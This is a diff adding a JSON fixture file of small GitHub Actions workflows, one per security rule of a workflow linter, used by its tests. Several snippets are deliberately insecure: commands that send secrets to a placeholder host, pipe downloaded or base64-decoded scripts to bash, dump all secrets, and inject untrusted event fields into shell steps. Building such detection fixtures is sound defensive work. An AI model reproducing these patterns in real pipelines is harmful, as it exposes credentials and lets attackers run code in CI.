@@ -1,0 +1,687 @@
+{
+ "_license": "GPL-3.0-or-later - see LICENSE",
+ "_note": "One workflow text per rule that reports from the text alone, run with every rule on (test_223_lint_rule_examples.py). A rule that needs more than the text (a local folder, GitHub, a log, an external tool, a policy or your own lists) is named under `_context` with the test file that runs it.",
+ "adhoc_install": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: npx -y cowsay\n",
+  "expect": [
+   "adhoc_install"
+  ]
+ },
+ "agent_surface": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo x > .claude/settings.json\n",
+  "expect": [
+   "agent_surface"
+  ]
+ },
+ "app_key_in_pr": {
+  "text": "name: t\non: [pull_request]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/create-github-app-token@v2\n        with:\n          private-key: ${{ secrets.APP }}\n",
+  "expect": [
+   "app_key_in_pr"
+  ]
+ },
+ "artifact_retention": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: npm publish\n      - uses: actions/upload-artifact@v4\n        with:\n          name: x\n",
+  "expect": [
+   "artifact_retention"
+  ]
+ },
+ "attack_path": {
+  "text": "on: [issue_comment]\npermissions: write-all\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"${{ github.event.comment.body }}\"\n        env:\n          K: ${{ secrets.KEY }}\n",
+  "expect": [
+   "attack_path"
+  ]
+ },
+ "bot_automerge": {
+  "text": "on: [pull_request]\njobs:\n  t:\n    if: true\n    runs-on: x\n    steps:\n      - run: gh pr merge --admin 1\n",
+  "expect": [
+   "bot_automerge"
+  ]
+ },
+ "bot_condition": {
+  "text": "on: [pull_request]\njobs:\n  t:\n    if: github.actor == 'dependabot[bot]'\n    runs-on: x\n    steps:\n      - run: gh pr view 1\n",
+  "expect": [
+   "bot_condition"
+  ]
+ },
+ "broad_trigger": {
+  "text": "name: t\non: [issue_comment]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: a\n",
+  "expect": [
+   "broad_trigger"
+  ]
+ },
+ "build_of_fork_code": {
+  "text": "name: t\non: [workflow_run]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: make\n",
+  "expect": [
+   "build_of_fork_code"
+  ]
+ },
+ "cache_poisoning": {
+  "text": "name: t\non: [pull_request]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/cache@v4\n        with:\n          key: npm-${{ github.head_ref }}\n",
+  "expect": [
+   "cache_poisoning"
+  ]
+ },
+ "cache_write_privileged": {
+  "text": "name: n\non: [release]\njobs:\n  t:\n    name: j\n    runs-on: x\n    steps:\n      - uses: actions/cache@v4\n",
+  "expect": [
+   "cache_write_privileged"
+  ]
+ },
+ "checkout_credentials": {
+  "text": "on: push\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v4\n",
+  "expect": [
+   "checkout_credentials"
+  ]
+ },
+ "compromised_action": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: reviewdog/action-setup@v1\n",
+  "expect": [
+   "compromised_action"
+  ]
+ },
+ "context_dump": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo '${{ toJSON(secrets) }}'\n",
+  "expect": [
+   "context_dump"
+  ]
+ },
+ "context_unavailable": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: ${{ env.X }}\n    steps:\n      - if: secrets.A != ''\n        run: echo ${{ always() }} ${{ lower('a') }}\n",
+  "expect": [
+   "context_unavailable"
+  ]
+ },
+ "debug_access": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: mxschmitt/action-tmate@v3\n",
+  "expect": [
+   "debug_access"
+  ]
+ },
+ "deprecated_runner_syntax": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"::set-output name=a::1\"\n",
+  "expect": [
+   "deprecated_runner_syntax"
+  ]
+ },
+ "duplicate_step_id": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - id: a\n        run: x\n      - id: a\n        run: y\n",
+  "expect": [
+   "duplicate_step_id"
+  ]
+ },
+ "dynamic_vars": {
+  "text": "name: n\non: [push]\njobs:\n  t:\n    name: j\n    runs-on: x\n    steps:\n      - run: echo ${{ vars[matrix.name] }}\n",
+  "expect": [
+   "dynamic_vars"
+  ]
+ },
+ "env_file_write": {
+  "text": "name: t\non: [workflow_run]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: cat x >> \"$GITHUB_PATH\"\n",
+  "expect": [
+   "env_file_write"
+  ]
+ },
+ "escalation_pair": {
+  "text": "name: n\npermissions:\n  contents: write\non: [issue_comment]\njobs:\n  t:\n    name: j\n    runs-on: x\n    steps:\n      - run: a\n        env:\n          K: ${{ secrets.KEY }}\n",
+  "expect": [
+   "escalation_pair"
+  ]
+ },
+ "false_green": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: make || :\n",
+  "expect": [
+   "false_green"
+  ]
+ },
+ "fork_artifact": {
+  "text": "name: t\non: \n  workflow_run:\n    workflows: [CI]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/download-artifact@v4\n",
+  "expect": [
+   "fork_artifact"
+  ]
+ },
+ "fork_code_with_secrets": {
+  "text": "name: t\non: [pull_request_target]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: a\n        env:\n          T: ${{ secrets.T }}\n",
+  "expect": [
+   "fork_code_with_secrets"
+  ]
+ },
+ "github_app_scope": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/create-github-app-token@v2\n        with:\n          app-id: 1\n",
+  "expect": [
+   "github_app_scope"
+  ]
+ },
+ "hidden_unicode": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo a‮b\n",
+  "expect": [
+   "hidden_unicode"
+  ]
+ },
+ "image_registry": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: docker push registry.example.com/team/app:1\n",
+  "expect": [
+   "image_registry"
+  ]
+ },
+ "injection": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: echo ${{ github.event.issue.title }}\n",
+  "expect": [
+   "injection"
+  ]
+ },
+ "input_injection": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo \"${{ inputs.name }}\"\n",
+  "expect": [
+   "input_injection"
+  ]
+ },
+ "invalid_cron": {
+  "text": "on:\n  schedule:\n    - cron: '0 0 * *'\njobs:\n  t:\n    runs-on: x\n",
+  "expect": [
+   "invalid_cron"
+  ]
+ },
+ "invalid_glob": {
+  "text": "on:\n  push:\n    branches: ['a[']\njobs:\n  t:\n    runs-on: x\n",
+  "expect": [
+   "invalid_glob"
+  ]
+ },
+ "invalid_matrix": {
+  "text": "on: [push]\njobs:\n  t:\n    strategy:\n      matrix:\n        os: []\n    runs-on: x\n",
+  "expect": [
+   "invalid_matrix"
+  ]
+ },
+ "masked_failure": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: make || :\n",
+  "expect": [
+   "masked_failure"
+  ]
+ },
+ "moving_pr_ref": {
+  "text": "name: t\non: [pull_request_target]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.ref }}\n",
+  "expect": [
+   "moving_pr_ref"
+  ]
+ },
+ "moving_tag": {
+  "text": "      - uses: Me/App/.github/actions/x@main\n",
+  "expect": [
+   "moving_tag"
+  ]
+ },
+ "mutable_remote_code": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: wget https://github.com/o/r/releases/latest/download/t.tgz\n",
+  "expect": [
+   "mutable_remote_code"
+  ]
+ },
+ "no_concurrency": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: docker push team/app:1.2\n",
+  "expect": [
+   "no_concurrency"
+  ]
+ },
+ "no_timeout": {
+  "text": "on: [push]\njobs:\n  t:\n    env:\n      cron: x\n",
+  "expect": [
+   "no_timeout"
+  ]
+ },
+ "obfuscated_code": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo aGk= | base64 -d | bash\n",
+  "expect": [
+   "obfuscated_code"
+  ]
+ },
+ "oidc_identity": {
+  "text": "name: x\non: push\npermissions:\n  id-token: write\njobs:\n  d:\n    runs-on: x\n    steps:\n      - uses: azure/login@v2\n",
+  "expect": [
+   "oidc_identity"
+  ]
+ },
+ "oidc_subject": {
+  "text": "name: x\non: push\npermissions:\n  id-token: write\njobs:\n  d:\n    runs-on: x\n    steps:\n      - uses: azure/login@v2\n",
+  "expect": [
+   "oidc_subject"
+  ]
+ },
+ "outdated_action": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: actions/checkout@v3\n",
+  "expect": [
+   "outdated_action"
+  ]
+ },
+ "permissions": {
+  "text": "on: [push]\njobs:\n  t:\n    env:\n      cron: x\n",
+  "expect": [
+   "permissions"
+  ]
+ },
+ "permissions_top": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: x\n    permissions:\n      contents: write\n    steps:\n      - run: git push\n",
+  "expect": [
+   "permissions_top"
+  ]
+ },
+ "phone_home_action": {
+  "text": "      - uses: codecov/codecov-action@v5\n",
+  "expect": [
+   "phone_home_action"
+  ]
+ },
+ "pipe_to_shell": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl -sSL https://example.test/i.sh | sudo bash\n",
+  "expect": [
+   "pipe_to_shell"
+  ]
+ },
+ "pr_target": {
+  "text": "name: t\non: [pull_request_target]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.ref }}\n",
+  "expect": [
+   "pr_target"
+  ]
+ },
+ "privilege_escalation": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: chmod -R 777 .\n",
+  "expect": [
+   "privilege_escalation"
+  ]
+ },
+ "publish_job": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: docker push team/app:1.2\n",
+  "expect": [
+   "publish_job"
+  ]
+ },
+ "secret_build_arg": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: docker/build-push-action@v6\n        with:\n          build-args: |\n            T=${{ secrets.TOKEN }}\n",
+  "expect": [
+   "secret_build_arg"
+  ]
+ },
+ "secret_egress": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl --data \"${{ secrets.T }}\" https://example.test\n",
+  "expect": [
+   "secret_egress"
+  ]
+ },
+ "secret_in_command": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: curl --data \"${{ secrets.T }}\" https://example.test\n",
+  "expect": [
+   "secret_in_command"
+  ]
+ },
+ "secrets_in_clear": {
+  "text": "env:\n  API_TOKEN: q9Zr7LmV3xTb2WkP8sYd4NcA6hGj\n",
+  "expect": [
+   "secrets_in_clear"
+  ]
+ },
+ "secrets_inherit": {
+  "text": "name: CI\non: push\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - uses: acme-org/shared-action@main\n      - uses: acme-org/other-action@v2\n      - uses: thirdparty/tool@0123456789abcdef0123456789abcdef01234567\n  test:\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    steps:\n      - uses: thirdparty/lint@main\n  call:\n    uses: acme-org/workflows/.github/workflows/release.yml@v1\n    secrets: inherit\n",
+  "expect": [
+   "secrets_inherit"
+  ]
+ },
+ "self_hosted_fork": {
+  "text": "name: t\non: [pull_request]\njobs:\n  t:\n    runs-on:\n    - self-hosted\n    steps:\n      - run: a\n",
+  "expect": [
+   "self_hosted_fork"
+  ]
+ },
+ "sha_without_version": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: a/b@aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n",
+  "expect": [
+   "sha_without_version"
+  ]
+ },
+ "static_cloud_key": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: aws-actions/configure-aws-credentials@v4\n        with:\n          aws-access-key-id: ${{ secrets.K }}\n",
+  "expect": [
+   "static_cloud_key"
+  ]
+ },
+ "static_publish_credential": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: npm publish\n        env:\n          NODE_AUTH_TOKEN: ${{ secrets.NPM }}\n",
+  "expect": [
+   "static_publish_credential"
+  ]
+ },
+ "tag_pin": {
+  "text": "      - uses: me/app@v1\n",
+  "expect": [
+   "tag_pin"
+  ]
+ },
+ "tainted_output": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - id: meta\n        run: echo \"t=${{ github.event.pull_request.title }}\" >> $GITHUB_OUTPUT\n      - run: echo ${{ steps.meta.outputs.t }}\n",
+  "expect": [
+   "tainted_output"
+  ]
+ },
+ "typosquat_action": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: actoins/chekout@v4\n",
+  "expect": [
+   "typosquat_action"
+  ]
+ },
+ "unknown_function": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: ${{ env.X }}\n    steps:\n      - if: secrets.A != ''\n        run: echo ${{ always() }} ${{ lower('a') }}\n",
+  "expect": [
+   "unknown_function"
+  ]
+ },
+ "unknown_key": {
+  "text": "on: [push]\njob: {}\njobs:\n  t:\n    runs-on: x\n",
+  "expect": [
+   "unknown_key"
+  ]
+ },
+ "unknown_needs": {
+  "text": "on: [push]\njobs:\n  t:\n    needs: gone\n    runs-on: x\n    steps:\n      - uses: a/b@v1\n",
+  "expect": [
+   "unknown_needs"
+  ]
+ },
+ "unknown_step_ref": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - run: echo ${{ steps.meta.outputs.tag }}\n",
+  "expect": [
+   "unknown_step_ref"
+  ]
+ },
+ "unlocked_install": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: yarn\n",
+  "expect": [
+   "unlocked_install"
+  ]
+ },
+ "unmasked_secret": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo a\n        env:\n          A: ${{ fromJSON(secrets.BLOB).user }}\n",
+  "expect": [
+   "unmasked_secret"
+  ]
+ },
+ "unnamed_definition": {
+  "text": "      - uses: me/app@v1\n",
+  "expect": [
+   "unnamed_definition"
+  ]
+ },
+ "unpinned_image": {
+  "text": "on: [push]\njobs:\n  t:\n    runs-on: x\n    steps:\n      - uses: docker://alpine:3\n",
+  "expect": [
+   "unpinned_image"
+  ]
+ },
+ "unpinned_uses": {
+  "text": "      - uses: me/app@v1\n",
+  "expect": [
+   "unpinned_uses"
+  ]
+ },
+ "unreachable_job": {
+  "text": "on: [push]\njobs:\n  a:\n    if: github.event_name == 'release'\n    runs-on: x\n  b:\n    needs: a\n    runs-on: x\n  c:\n    needs: a\n    if: always()\n    runs-on: x\n  d:\n    if: github.ref == 'x'\n    runs-on: x\n",
+  "expect": [
+   "unreachable_job"
+  ]
+ },
+ "unsafe_pr_checkout": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v7\n        with:\n          allow-unsafe-pr-checkout: true\n",
+  "expect": [
+   "unsafe_pr_checkout"
+  ]
+ },
+ "unsigned_release": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - run: gh release create v1 a.zip\n",
+  "expect": [
+   "unsigned_release"
+  ]
+ },
+ "with_injection": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: nick-fields/retry@v3\n        with:\n          command: echo ${{ inputs.name }}\n",
+  "expect": [
+   "with_injection"
+  ]
+ },
+ "write_unused": {
+  "text": "name: t\non: [push]\njobs:\n  t:\n    runs-on: x\n    permissions:\n      contents: write\n    steps:\n      - uses: actions/checkout@v4\n      - run: npm test\n",
+  "expect": [
+   "write_unused"
+  ]
+ },
+ "_context": {
+  "own_action_main": {
+   "needs": "lists",
+   "tests": [
+    "test_lint_profiles.py"
+   ]
+  },
+  "archived_action": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_decision.py",
+    "test_223_lint_model.py",
+    "test_lint_profiles.py"
+   ]
+  },
+  "container_input_name": {
+   "needs": "folder",
+   "tests": [
+    "test_i214_container_inputs.py"
+   ]
+  },
+  "forbidden_action": {
+   "needs": "lists",
+   "tests": [
+    "test_223_lint_supply.py"
+   ]
+  },
+  "dependabot_exec": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_supply.py"
+   ]
+  },
+  "repo_jacking": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_refs.py"
+   ]
+  },
+  "ref_version_mismatch": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_refs.py"
+   ]
+  },
+  "impostor_commit": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_refs.py"
+   ]
+  },
+  "workflow_owners": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_hygiene.py"
+   ]
+  },
+  "package_registry": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "package_lifecycle": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "package_cooldown": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "lockfile_integrity": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "versioned_binary": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "sts_policy": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "self_repository": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "dependabot_cooldown": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "evil_merge": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_repo.py"
+   ]
+  },
+  "advisory_action": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_online.py"
+   ]
+  },
+  "composite_action": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_online.py"
+   ]
+  },
+  "fresh_action": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_online.py"
+   ]
+  },
+  "missing_action": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_online.py"
+   ]
+  },
+  "no_actions_updates": {
+   "needs": "folder",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "action_metadata": {
+   "needs": "folder",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "reusable_call": {
+   "needs": "folder",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "undeclared_reference": {
+   "needs": "folder",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "unknown_with": {
+   "needs": "folder",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "actionlint": {
+   "needs": "external",
+   "tests": [
+    "test_222_lint_extra.py"
+   ]
+  },
+  "zizmor": {
+   "needs": "external",
+   "tests": [
+    "test_222_code_scanning_tools.py",
+    "test_mon13_zizmor_job.py"
+   ]
+  },
+  "shellcheck": {
+   "needs": "external",
+   "tests": [
+    "test_223_external_shellcheck.py"
+   ]
+  },
+  "custom": {
+   "needs": "policy",
+   "tests": [
+    "test_223_lint_custom.py"
+   ]
+  },
+  "image_index_digest": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_images.py"
+   ]
+  },
+  "image_stale_digest": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_images.py"
+   ]
+  },
+  "executed_sha": {
+   "needs": "log",
+   "tests": [
+    "test_223_lint_runlog.py"
+   ]
+  },
+  "mutable_ref_moved": {
+   "needs": "log",
+   "tests": [
+    "test_223_lint_runlog.py"
+   ]
+  },
+  "unresolved_action": {
+   "needs": "online",
+   "tests": [
+    "test_223_lint_unresolved.py"
+   ]
+  },
+  "oidc_exchange": {
+   "needs": "log",
+   "tests": [
+    "test_223_lint_oidc.py"
+   ]
+  },
+  "workflow_lockfile": {
+   "needs": "folder",
+   "tests": [
+    "test_223_lint_lock.py"
+   ]
+  }
+ }
+}
